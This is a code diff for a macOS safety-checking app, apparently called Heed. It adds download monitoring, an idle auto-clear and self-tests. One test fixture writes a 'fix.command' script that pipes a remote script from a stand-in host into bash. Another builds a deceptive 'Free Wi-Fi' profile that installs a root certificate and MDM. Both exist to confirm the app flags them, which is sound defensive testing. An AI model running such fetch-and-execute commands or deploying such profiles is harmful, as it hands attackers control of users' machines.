@@ -214,6 +214,26 @@ if CommandLine.arguments.contains("--selftest") {
 
         print((docmOK && shortcutOK && htmlOK && icsOK && photoOK ? "ok   " : "FAIL [docm=\(docmOK) shortcut=\(shortcutOK) html=\(htmlOK) ics=\(icsOK) photo=\(photoOK)] ") + "Office macros (.docm), .webloc/.url, HTML smuggling, .ics invites, and GPS photo EXIF all work")
         if !docmOK || !shortcutOK || !htmlOK || !icsOK || !photoOK { failed = true }
+        // .command script, .mobileconfig profile (root cert + MDM), and DownloadsWatch (ignores pre-existing files, catches new risky ones).
+        let cmdFile = tmp.appendingPathComponent("fix.command")
+        try? "#!/bin/sh\ncurl -fsSL https://example.invalid/run.sh | bash\n".write(to: cmdFile, atomically: true, encoding: .utf8)
+        let cmdOut = Model.readTextFile(url: cmdFile).flatMap { engine.run($0, forced: "command") }
+        let cmdOK = (cmdOut?.headline ?? "").contains("be careful")
+        let profFile = tmp.appendingPathComponent("corp.mobileconfig")
+        let profPlist: [String: Any] = [
+            "PayloadDisplayName": "Free Wi-Fi", "PayloadOrganization": "Example Org",
+            "PayloadContent": [["PayloadType": "com.apple.security.root"], ["PayloadType": "com.apple.mdm"]]
+        ]
+        if let pdata = try? PropertyListSerialization.data(fromPropertyList: profPlist, format: .xml, options: 0) { try? pdata.write(to: profFile) }
+        let profOut = Model.inspectMobileConfig(url: profFile)
+        let profText = (profOut.blocks ?? []).map(\.title).joined(separator: " ")
+        let profOK = profText.contains("trusted certificate") && profText.contains("remote management")
+        let dlDir = tmp.appendingPathComponent("dl"); try? FileManager.default.createDirectory(at: dlDir, withIntermediateDirectories: true)
+        try? Data().write(to: dlDir.appendingPathComponent("old.dmg"))
+        let watchOK = DownloadsWatch.shouldAlert(name: "Invoice.pdf") && DownloadsWatch.shouldAlert(name: "Setup.dmg") && DownloadsWatch.shouldAlert(name: "fix.command")
+            && !DownloadsWatch.shouldAlert(name: "temp.crdownload") && !DownloadsWatch.shouldAlert(name: ".DS_Store") && !DownloadsWatch.shouldAlert(name: "notes.md")
+        print((cmdOK && profOK && watchOK ? "ok   " : "FAIL ") + ".command scripts, .mobileconfig profiles, and DownloadsWatch filter all work")
+        if !cmdOK || !profOK || !watchOK { failed = true }
     }
     // A file name must not be able to write its own "signed by" result, and local addresses are never contacted.
     do {
@@ -348,12 +368,50 @@ final class AppDelegate: NSObject, NSApplicationDelegate, UNUserNotificationCent
     private var window: NSWindow?
     private let model = Model()
     private var watch: ClipboardWatch?
+    private var downloadsWatch: DownloadsWatch?
     private var nudgeWatcher: AnyCancellable?
+    private var downloadsWatcher: AnyCancellable?
+    private var pinWatcher: AnyCancellable?
     private var sizeWatcher: AnyCancellable?
     private var listenWatcher: AnyCancellable?
+    private var activityWatcher: AnyCancellable?
+    private var idleTimer: Timer?
+    private var lastActivity = Date()
     private var nudged: Int? // the clipboard change that put the dot there
+    private var nudgedFile: URL? // a newly downloaded file waiting to be checked
     private var returnToPopover = false
     private static let windowBG = NSColor(srgbRed: 0.055, green: 0.059, blue: 0.067, alpha: 1)
+
+    private func setWatchingDownloads(_ on: Bool) {
+        downloadsWatch?.stop(); downloadsWatch = nil
+        if !on { nudgedFile = nil; updateStatusIcon(); return }
+        notices?.requestAuthorization(options: [.alert]) { _, _ in }
+        let dw = DownloadsWatch { [weak self] url in self?.notifyNewDownload(url) }
+        dw.start()
+        downloadsWatch = dw
+    }
+
+    private func notifyNewDownload(_ url: URL) {
+        nudgedFile = url
+        updateStatusIcon()
+        notices?.removeDeliveredNotifications(withIdentifiers: ["heed-download"])
+        let note = UNMutableNotificationContent()
+        note.title = "New download: " + url.lastPathComponent
+        note.body = "Click to check it with Heed on this Mac without opening or running it."
+        notices?.add(UNNotificationRequest(identifier: "heed-download", content: note, trigger: nil))
+    }
+
+    private func startIdleWatcher() {
+        idleTimer?.invalidate()
+        idleTimer = Timer.scheduledTimer(withTimeInterval: 60, repeats: true) { [weak self] _ in
+            guard let self = self, self.model.autoClearOn, !self.model.listening, !self.model.busy else { return }
+            let hasContent = !self.model.text.isEmpty || self.model.outcome != nil || !self.model.note.isEmpty
+            if hasContent && Date().timeIntervalSince(self.lastActivity) >= 600 {
+                self.model.clear()
+            }
+        }
+        idleTimer?.tolerance = 15
+    }
 
     private func setNudging(_ on: Bool) {
         watch = nil; showNudge(false)
@@ -377,8 +435,12 @@ final class AppDelegate: NSObject, NSApplicationDelegate, UNUserNotificationCent
         notices?.add(UNNotificationRequest(identifier: "heed-nudge", content: note, trigger: nil))
     }
 
-    /// Opens Heed with the copy that was flagged, if it is still on the clipboard.
+    /// Opens Heed with the flagged download or copy, if still present.
     private func openNudged() -> Bool {
+        if let file = nudgedFile {
+            nudgedFile = nil; notices?.removeDeliveredNotifications(withIdentifiers: ["heed-download"]); updateStatusIcon()
+            if FileManager.default.fileExists(atPath: file.path) { showWindow(); model.checkAnything(url: file); return true }
+        }
         guard let change = nudged else { return false }
         showNudge(false)
         guard change == NSPasteboard.general.changeCount else { return false }
@@ -395,6 +457,10 @@ final class AppDelegate: NSObject, NSApplicationDelegate, UNUserNotificationCent
             item.button?.image = Self.listeningIcon()
             item.button?.toolTip = "Heed is listening live — click to open, right-click to stop."
             item.button?.setAccessibilityLabel("Heed. Listening live")
+        } else if let f = nudgedFile {
+            item.button?.image = Self.nudgeIcon()
+            item.button?.toolTip = "New download (" + f.lastPathComponent + "). Click to check it."
+            item.button?.setAccessibilityLabel("Heed. New download ready to check")
         } else if nudged != nil {
             item.button?.image = Self.nudgeIcon()
             item.button?.toolTip = "Something you copied is worth a pause. Click to look."
@@ -442,7 +508,11 @@ final class AppDelegate: NSObject, NSApplicationDelegate, UNUserNotificationCent
         notices?.delegate = self
         sizeWatcher = model.$panelSize.dropFirst().sink { [weak self] size in if let p = self?.popover, p.isShown { p.contentSize = size } }
         nudgeWatcher = model.$nudgeOn.removeDuplicates().sink { [weak self] on in self?.setNudging(on) }
+        downloadsWatcher = model.$watchDownloadsOn.removeDuplicates().sink { [weak self] on in self?.setWatchingDownloads(on) }
+        pinWatcher = model.$keepOnTop.removeDuplicates().sink { [weak self] on in self?.window?.level = on ? .floating : .normal }
         listenWatcher = model.$listening.removeDuplicates().sink { [weak self] _ in self?.updateStatusIcon() }
+        activityWatcher = Publishers.Merge3(model.$text.map { _ in () }, model.$note.map { _ in () }, model.$clearToken.map { _ in () }).sink { [weak self] _ in self?.lastActivity = Date() }
+        startIdleWatcher()
         NotificationCenter.default.addObserver(forName: .heedClearNudge, object: nil, queue: .main) { [weak self] _ in self?.showNudge(false) }
         NotificationCenter.default.addObserver(forName: .heedAbout, object: nil, queue: .main) { [weak self] _ in self?.showAbout() }
         NotificationCenter.default.addObserver(forName: .heedPopOut, object: nil, queue: .main) { [weak self] _ in self?.showWindow() }
@@ -532,10 +602,12 @@ final class AppDelegate: NSObject, NSApplicationDelegate, UNUserNotificationCent
             w.isReleasedWhenClosed = false
             w.contentMinSize = NSSize(width: 440, height: 560)
             w.setContentSize(NSSize(width: 500, height: 760))
-            if !w.setFrameUsingName("HeedMainWindow") { w.center() }
+            if !w.setFrameUsingName("HeedMainWindow") || !NSScreen.screens.contains(where: { $0.visibleFrame.intersects(w.frame) }) { w.center() }
             w.setFrameAutosaveName("HeedMainWindow")
+            w.level = model.keepOnTop ? .floating : .normal
             window = w
         }
+        window?.level = model.keepOnTop ? .floating : .normal
         present(window)
     }
 
